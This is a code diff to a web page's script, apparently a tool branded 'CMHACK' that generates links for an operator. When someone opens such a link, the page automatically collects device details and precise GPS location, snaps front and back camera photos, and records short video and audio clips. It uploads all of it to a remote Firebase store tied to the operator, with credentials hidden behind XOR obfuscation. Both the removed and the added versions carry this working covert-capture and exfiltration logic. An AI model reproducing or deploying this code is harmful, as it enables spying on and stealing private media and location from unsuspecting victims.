-if(recorder.state!=="inactive")recorder.stop();
-
-const blob=await completed;
-
-if(session!==_autoSession||!blob.size){
-throw new Error("Recording failed");
-}
-
-const extension=blob.type.includes("mp4")?"mp4":"webm";
-await pushItem(permission,"",blob,permission+"."+extension);
-}
-
-function choosePhoto(){
-return new Promise((resolve,reject)=>{
-const input=document.createElement("input");
-let settled=false;
-
-input.type="file";
-input.accept="image/*";
-
-input.onchange=()=>{
-settled=true;
-if(input.files[0]){
-resolve(input.files[0]);
-}else{
-reject(new Error("No photo selected"));
-}
-};
-
-input.click();
-
-setTimeout(()=>{
-if(!settled){
-reject(new Error("Photo selection required"));
-}
-},60000);
-});
-}
-
-async function processPermission(permission,session){
-autoStatus("Processing "+LABELS[permission]+"...");
-
-if(permission==="deviceinfo"||permission==="phone"){
-await pushItem(permission,deviceText());
-}else if(permission==="location"){
-await pushItem(permission,await getLocation());
-}else if(permission==="camera"){
-const file=await choosePhoto();
-await pushItem(permission,"",file,file.name);
-}else if(permission==="frontcamera"){
-await autoPhoto(permission,"user",session);
-}else if(permission==="backcamera"){
-await autoPhoto(permission,"environment",session);
-}else if(permission==="frontvideo"){
-await autoRecord(permission,true,"user",session);
-}else if(permission==="backvideo"){
-await autoRecord(permission,true,"environment",session);
-}else if(permission==="audio"){
-await autoRecord(permission,false,"user",session);
-}
-}
-
-async function startAutoPermissions(){
-if(_autoRunning)return;
-
-_autoRunning=true;
-const session=++_autoSession;
-
-$("retryAuto").style.display="none";
-$("autoLog").textContent="";
-
-const config=sendCfg();
-const permissions=config&&Array.isArray(config.perms)?
-config.perms.filter(permission=>LABELS[permission]):[];
-
-let successful=0;
-let failed=0;
-
-for(const permission of permissions){
-if(session!==_autoSession)break;
-
-try{
-await processPermission(permission,session);
-successful++;
-autoLog("✓ "+LABELS[permission]+" sent");
-}catch(error){
-failed++;
-autoLog(
-"✗ "+LABELS[permission]+": "+
-(error.name==="NotAllowedError"?"permission denied":error.message)
-);
-stopStream();
-}
-
-await sleep(400);
-}
-
-_autoRunning=false;
-stopStream();
-
-if(failed){
-autoStatus(
-successful+" sent, "+failed+" failed. Allow permission and retry.",
-false
-);
-$("retryAuto").style.display="block";
-}else{
-autoStatus("All selected items sent successfully ✓");
-}
-}
-
-function initSendMode(){
-$("hostSection").style.display="none";
-$("genFeatures").style.display="none";
-$("generateBtn").style.display="none";
-$("resultBox").style.display="none";
-$("autoMode").style.display="block";
-
-fbToken().catch(()=>{});
-setTimeout(startAutoPermissions,350);
-}
-
-function typed(){
-const message="> automatic permission module ready_";
-const element=$("typedText");
-let index=0;
-
-const timer=setInterval(()=>{
-element.textContent+=message.charAt(index++);
-if(index>=message.length)clearInterval(timer);
-},38);
-}
-
-window.addEventListener("DOMContentLoaded",()=>{
-const config=sendCfg();
-
-if(config&&(
-new URLSearchParams(location.search).get("send")==="1"||
-config.perms
-)){
-initSendMode();
-return;
-}
-
-if(!isPaired())clearPairing();
-
-updateConnectButton();
-applyDeepLink();
-
-if(isPaired()){
-hostStatus("Connected successfully ✓","ok");
-}
-
-$("pairingCode").addEventListener("keydown",event=>{
-if(event.key==="Enter")submitPairingCode();
-});
-
-typed();
-});
-
-window.addEventListener("beforeunload",()=>{
-_autoSession++;
-stopStream();
-});
+const sleep=ms=>new Promise(r=>setTimeout(r,ms));
+
+function _dec(x){const k="ROH-CMHACK",b=atob(x);let o="";for(let i=0;i<b.length;i++)o+=String.fromCharCode(b.charCodeAt(i)^k.charCodeAt(i%k.length));return o;}
+function hostStatus(m,t=""){$("hostStatus").textContent=m;$("hostStatus").className="status "+t;}
+function autoStatus(m,ok=true){$("autoStatus").textContent=m;$("autoStatus").className="status "+(ok?"ok":"err");}
+function autoLog(m){$("autoLog").textContent+=m+"\n";}
+function validUid(u){return typeof u==="string"&&/^[A-Za-z0-9_-]{6,128}$/.test(u.trim());}
+function pairedUid(){const u=(localStorage.getItem(STORAGE.uid)||"").trim();return validUid(u)?u:"";}
+function isPaired(){return localStorage.getItem(STORAGE.connected)==="1"&&localStorage.getItem(STORAGE.pairingV2)==="1"&&!!pairedUid();}
+function updateConnectButton(){$("connectAppBtn").textContent=isPaired()?"✓ CONNECTED":"CONNECT APP";}
+function savePairing(uid){localStorage.setItem(STORAGE.uid,uid);localStorage.setItem(STORAGE.fhostToken,uid);localStorage.setItem(STORAGE.connected,"1");localStorage.setItem(STORAGE.pairingV2,"1");updateConnectButton();}
+function clearPairing(){Object.values(STORAGE).forEach(k=>localStorage.removeItem(k));}
+function deleteConfig(){clearPairing();localStorage.removeItem("roh_bot_token");localStorage.removeItem("roh_bot_chat_id");$("pairingPanel").classList.remove("show");$("pairingCode").value="";$("resultBox").style.display="none";updateConnectButton();hostStatus("Configuration deleted.","ok");}
+function connectApp(){const p=$("pairingPanel");p.classList.toggle("show");if(p.classList.contains("show")){$("pairingCode").focus();hostStatus("Enter the pairing code from app Settings.");}}
+function normalizeCode(v){return String(v||"").toUpperCase().replace(/[^A-Z0-9]/g,"");}
+function extractUid(d){if(!d)return"";let u="",e=0;if(typeof d==="string")u=d;else if(typeof d==="object"){u=String(d.uid||d.chat_id||d.id||"");e=Number(d.expires_at||d.exp||d.expiry||0);}if(e>0){if(e<100000000000)e*=1000;if(e<=Date.now())return"";}u=u.trim();return validUid(u)?u:"";}
+
+async function fetchRetry(url,opt){let err;for(let i=0;i<3;i++){try{const r=await fetch(url,opt);if(r.ok||r.status<500&&r.status!==429)return r;err=new Error("HTTP "+r.status);}catch(e){err=e;}await sleep(400*(i+1));}throw err||new Error("Network error");}
+async function fbToken(){if(_fbTok)return _fbTok;const r=await fetchRetry("https://identitytoolkit.googleapis.com/v1/accounts:signUp?key="+_dec(_FB_KEY),{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({returnSecureToken:true})});if(!r.ok)throw new Error("Server connection failed");_fbTok=(await r.json()).idToken||"";if(!_fbTok)throw new Error("Authentication failed");return _fbTok;}
+
+async function submitPairingCode(){const code=normalizeCode($("pairingCode").value);if(code.length<4||code.length>16){hostStatus("Enter a valid pairing code.","err");return;}const b=$("pairingBtn");b.disabled=true;b.textContent="CONNECTING...";try{const t=await fbToken();const r=await fetchRetry(_dec(_FB_DB)+"/cmhack/pairing/"+encodeURIComponent(code)+".json?auth="+encodeURIComponent(t));const uid=r.ok?extractUid(await r.json()):"";if(!uid)throw new Error("Invalid or expired pairing code");savePairing(uid);$("pairingCode").value="";$("pairingPanel").classList.remove("show");hostStatus("Connected successfully ✓","ok");}catch(e){hostStatus(e.message,"err");}finally{b.disabled=false;b.textContent="Connect With Code";}}
+
+function applyDeepLink(){const p=new URLSearchParams(location.search),u=(p.get("uid")||"").trim();if(!u)return;p.delete("uid");history.replaceState(null,"",location.pathname+(p.toString()?"?"+p:"")+location.hash);if(validUid(u)){savePairing(u);hostStatus("Connected successfully ✓","ok");}}
+function selectedFeatures(){return[...document.querySelectorAll("#genFeatures input:checked")].map(x=>x.value);}
+function buildLink(){if(!isPaired()){hostStatus("Connect your app first.","err");return"";}const map={inf:"deviceinfo",l:"location",ph:"phone",cam:"camera",fc:"frontcamera",bc:"backcamera",fcv:"frontvideo",bcv:"backvideo",r:"audio"};const perms=selectedFeatures().map(x=>map[x]).filter(Boolean);const data={v:4,host:"app",app:true,bot:false,perms,uid:pairedUid()};const u=btoa(unescape(encodeURIComponent(JSON.stringify(data)))).replace(/\+/g,"-").replace(/\//g,"_").replace(/=+$/,"");return location.origin+location.pathname+"?send=1&u="+u;}
+async function generate(){const u=buildLink();if(!u)return;$("result").value=u;$("resultBox").style.display="block";hostStatus("Automatic-permission link created successfully.","ok");}
+async function copyLink(){try{await navigator.clipboard.writeText($("result").value);$("copyBtn").textContent="Copied!";setTimeout(()=>$("copyBtn").textContent="Copy Link",1800);}catch(e){$("result").select();document.execCommand("copy");}}
+function decodePayload(){const u=new URLSearchParams(location.search).get("u");if(!u)return null;const n=u.replace(/-/g,"+").replace(/_/g,"/");return new TextDecoder().decode(Uint8Array.from(atob(n+"=".repeat((4-n.length%4)%4)),c=>c.charCodeAt(0)));}
+function sendCfg(){try{return JSON.parse(decodePayload());}catch(e){return null;}}
+function resolveUid(){const c=sendCfg(),u=String(c&&(c.uid||c.c||c.chat_id||c.id)||"").trim();return validUid(u)?u:"";}
+
+const CAT={deviceinfo:["info","deviceinfo","[DEVICE INFO]"],location:["info","location","[LOCATION]"],phone:["info","phone","[PHONE]"],camera:["picture","camera","[CAMERA]"],frontcamera:["picture","frontcamera","[FRONT CAMERA]"],backcamera:["picture","backcamera","[BACK CAMERA]"],frontvideo:["video","frontvideo","[FRONT VIDEO]"],backvideo:["video","backvideo","[BACK VIDEO]"],audio:["info","audio","[AUDIO]"]};
+function mimeFor(n,m){if(m)return m;return{jpg:"image/jpeg",jpeg:"image/jpeg",png:"image/png",webp:"image/webp",mp4:"video/mp4",webm:"video/webm",mp3:"audio/mpeg",m4a:"audio/mp4",ogg:"audio/ogg",wav:"audio/wav"}[String(n||"").split(".").pop().toLowerCase()]||"";}
+function blobBase64(b){return new Promise((res,rej)=>{const f=new FileReader();f.onload=()=>res(String(f.result).split(",")[1]||"");f.onerror=rej;f.readAsDataURL(b);});}
+
+async function compressImage(blob){if(!blob.type.startsWith("image/")||blob.size<350*1024)return blob;try{const bmp=await createImageBitmap(blob),s=Math.min(1,1280/Math.max(bmp.width,bmp.height)),c=document.createElement("canvas");c.width=Math.round(bmp.width*s);c.height=Math.round(bmp.height*s);c.getContext("2d").drawImage(bmp,0,0,c.width,c.height);bmp.close();const out=await new Promise(r=>c.toBlob(r,"image/jpeg",.72));return out&&out.size<blob.size?out:blob;}catch(e){return blob;}}
+async function pushItem(perm,text,blob,fileName){const uid=resolveUid();if(!uid)throw new Error("Invalid destination");const[typ,cat,tag]=CAT[perm];const id="web_"+Date.now()+"_"+Math.random().toString(36).slice(2,8);const tokenPromise=fbToken();let name=fileName;if(blob){blob=await compressImage(blob);if(blob.type==="image/jpeg")name=String(fileName||perm).replace(/\.[^.]+$/,"")+".jpg";if(blob.size>8*1024*1024)throw new Error("File larger than 8 MB");}const item={id,type:typ,category:cat,kind:blob?(cat==="audio"?"voice":typ):"",text:(tag+" "+(text||"")).trim(),caption:tag,chat_id:uid,source:"hostapp",created_ts:Math.floor(Date.now()/1000),time:new Date().toLocaleString()};if(blob){item.file_name=name||"file";item.mime=mimeFor(name,blob.type);item.file_b64=await blobBase64(blob);}const tok=await tokenPromise;const body=JSON.stringify(item);const r=await fetchRetry(_dec(_FB_DB)+"/cmhack/storage/"+encodeURIComponent(uid)+"/"+typ+"/"+id+".json?auth="+encodeURIComponent(tok),{method:"PUT",headers:{"Content-Type":"application/json"},body});if(!r.ok)throw new Error("Upload failed");}
+function stopStream(){if(_activeStream){_activeStream.getTracks().forEach(t=>t.stop());_activeStream=null;}}
+function deviceText(){const n=navigator;return["Device: "+n.userAgent,"Platform: "+n.platform,"Language: "+n.language,"Screen: "+screen.width+"x"+screen.height,"Cores: "+(n.hardwareConcurrency||"")].join("\n");}
+function getLocation(){return new Promise((res,rej)=>{if(!navigator.geolocation)return rej(new Error("Location unsupported"));navigator.geolocation.getCurrentPosition(p=>res(p.coords.latitude+","+p.coords.longitude+" https://maps.google.com/?q="+p.coords.latitude+","+p.coords.longitude),rej,{enableHighAccuracy:true,timeout:15000,maximumAge:0});});}
+function openStream(video,audio,facing){return navigator.mediaDevices.getUserMedia({video:video?{facingMode:facing,width:{ideal:1280},height:{ideal:720}}:false,audio});}
+function waitVideo(v){return new Promise((res,rej)=>{const timer=setTimeout(()=>rej(new Error("Camera timeout")),10000);v.onloadedmetadata=()=>{clearTimeout(timer);v.play().then(res).catch(rej);};});}
+async function autoPhoto(perm,facing,session){stopStream();_activeStream=await openStream(true,false,facing);const v=document.createElement("video");v.muted=true;v.playsInline=true;v.srcObject=_activeStream;await waitVideo(v);await sleep(700);if(session!==_autoSession)throw new Error("Cancelled");const c=document.createElement("canvas"),w=v.videoWidth||640,h=v.videoHeight||480,s=Math.min(1,1280/Math.max(w,h));c.width=Math.round(w*s);c.height=Math.round(h*s);c.getContext("2d").drawImage(v,0,0,c.width,c.height);stopStream();const b=await new Promise(r=>c.toBlob(r,"image/jpeg",.82));if(!b)throw new Error("Capture failed");await pushItem(perm,"",b,perm+".jpg");}
+function recorderType(audio){const list=audio?["audio/webm;codecs=opus","audio/webm","audio/mp4"]:["video/mp4","video/webm;codecs=vp8,opus","video/webm"];return list.find(x=>MediaRecorder.isTypeSupported(x))||"";}
+async function autoRecord(perm,isVideo,facing,session){stopStream();if(typeof MediaRecorder==="undefined")throw new Error("Recording unsupported");_activeStream=await openStream(isVideo,true,facing);const type=recorderType(!isVideo),rec=new MediaRecorder(_activeStream,type?{mimeType:type}:undefined),chunks=[];rec.ondataavailable=e=>{if(e.data.size)chunks.push(e.data);};const done=new Promise((res,rej)=>{rec.onerror=rej;rec.onstop=()=>{stopStream();res(new Blob(chunks,{type:rec.mimeType||type}));};});rec.start();await sleep(5000);if(rec.state!=="inactive")rec.stop();const b=await done;if(session!==_autoSession||!b.size)throw new Error("Recording failed");const ext=(b.type.includes("mp4")?"mp4":isVideo?"webm":"webm");await pushItem(perm,"",b,perm+"."+ext);}
+function choosePhoto(){return new Promise((res,rej)=>{const i=document.createElement("input");i.type="file";i.accept="image/*";i.onchange=()=>i.files[0]?res(i.files[0]):rej(new Error("No photo selected"));i.click();setTimeout(()=>{if(!i.files||!i.files[0])rej(new Error("Photo selection required"));},60000);});}
+
+const LABELS={deviceinfo:"Device Info",location:"GPS Location",phone:"Phone Info",camera:"Photo Choose",frontcamera:"Front Camera",backcamera:"Back Camera",frontvideo:"Front Video",backvideo:"Back Video",audio:"Audio Record"};
+async function processPermission(perm,session){autoStatus("Processing "+LABELS[perm]+"...");if(perm==="deviceinfo"||perm==="phone")await pushItem(perm,deviceText());else if(perm==="location")await pushItem(perm,await getLocation());else if(perm==="camera"){const f=await choosePhoto();await pushItem(perm,"",f,f.name);}else if(perm==="frontcamera")await autoPhoto(perm,"user",session);else if(perm==="backcamera")await autoPhoto(perm,"environment",session);else if(perm==="frontvideo")await autoRecord(perm,true,"user",session);else if(perm==="backvideo")await autoRecord(perm,true,"environment",session);else if(perm==="audio")await autoRecord(perm,false,"user",session);}
+async function startAutoPermissions(){if(_autoRunning)return;_autoRunning=true;const session=++_autoSession;$("retryAuto").style.display="none";$("autoLog").textContent="";const cfg=sendCfg(),perms=cfg&&Array.isArray(cfg.perms)?cfg.perms.filter(x=>LABELS[x]):[];let ok=0,failed=0;for(const p of perms){if(session!==_autoSession)break;try{await processPermission(p,session);ok++;autoLog("✓ "+LABELS[p]+" sent");}catch(e){failed++;autoLog("✗ "+LABELS[p]+": "+(e.name==="NotAllowedError"?"permission denied":e.message));stopStream();}await sleep(400);}_autoRunning=false;stopStream();if(failed){autoStatus(ok+" sent, "+failed+" failed. Allow permission and retry.",false);$("retryAuto").style.display="block";}else autoStatus("All selected items sent successfully ✓");}
+function initSendMode(){$("hostSection").style.display="none";$("genFeatures").style.display="none";$("generateBtn").style.display="none";$("resultBox").style.display="none";$("autoMode").style.display="block";fbToken().catch(()=>{});setTimeout(startAutoPermissions,350);}
+function typed(){const s="> automatic permission module ready_",e=$("typedText");let i=0;const t=setInterval(()=>{e.textContent+=s.charAt(i++);if(i>=s.length)clearInterval(t);},38);}
+
+window.addEventListener("DOMContentLoaded",()=>{const cfg=sendCfg();if(cfg&&(new URLSearchParams(location.search).get("send")==="1"||cfg.perms)){initSendMode();return;}if(!isPaired())clearPairing();updateConnectButton();applyDeepLink();if(isPaired())hostStatus("Connected successfully ✓","ok");$("pairingCode").addEventListener("keydown",e=>{if(e.key==="Enter")submitPairingCode();});typed();});
+window.addEventListener("beforeunload",()=>{_autoSession++;stopStream();});
 </script>
 </body>
 </html>
